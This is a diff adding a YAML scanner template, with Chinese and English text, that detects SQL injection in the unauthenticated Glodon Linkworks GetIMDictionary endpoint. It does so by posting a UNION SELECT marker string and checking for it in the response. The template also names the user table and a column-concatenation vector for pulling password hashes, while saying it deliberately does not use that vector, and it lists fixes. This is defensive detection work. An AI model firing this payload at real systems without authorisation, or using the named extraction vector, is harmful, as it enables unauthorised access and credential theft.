@@ -1,0 +1,77 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0496
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /Webservice/IM/Config/ConfigService.asmx/GetIMDictionary
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: dasdas=&key=1' UNION ALL SELECT 'tsstest123' --
+    AdditionalParams: ""
+    Remark: 对 key 参数提交 union 标记串，验证是否直接拼接进 SQL 并回显
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 广联达 Linkworks GetIMDictionary SQL注入
+    Description: |-
+      广联达 Linkworks 办公平台的 /Webservice/IM/Config/ConfigService.asmx/GetIMDictionary
+      接口（未鉴权）把 key 参数直接拼进 SQL，未认证即可 union 查询 T_ORG_USER 表拖取账号与口令 MD5。
+      （**union 回显判定**）：提交 key=1' UNION ALL SELECT 'tsstest123' --，响应出现标记串
+      tsstest123 即判定（只回显只读标记，不取真实数据）。
+      已知边界：接口关闭/自定义错误页时漏报；语料原文的拖库向量（concat(F_CODE,':',F_PWD_MD5)）属敏感
+      操作，本模版不采用。
+    Solution: 升级广联达 Linkworks 到官方修复版本；key 参数化查询；Webservice 接口增加鉴权；审计 T_ORG_USER 是否被拖取并轮换口令。
+    AffectedProducts: 广联达 Linkworks GTP-IM 办公平台
+  en:
+    Name: Glodon Linkworks GetIMDictionary SQL Injection
+    Description: |-
+      The /Webservice/IM/Config/ConfigService.asmx/GetIMDictionary endpoint of the Glodon Linkworks
+      platform (unauthenticated) concatenates the key parameter into SQL; unauthenticated union queries against
+      T_ORG_USER can extract accounts and password MD5s.
+      Judgment basis (**union echo judgment**): key=1' UNION ALL SELECT 'tsstest123' -- — the marker in the
+      response confirms it (read-only marker only, no real data).
+      Known limitations: a disabled endpoint or custom error page causes misses; the corpus's data-extraction
+      vector (concat(F_CODE,':',F_PWD_MD5)) is sensitive and not used here.
+    Solution: Upgrade Glodon Linkworks to the official fixed version; parameterize key; add authentication to the Webservice; audit T_ORG_USER access and rotate passwords.
+    AffectedProducts: Glodon Linkworks GTP-IM collaboration platform
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
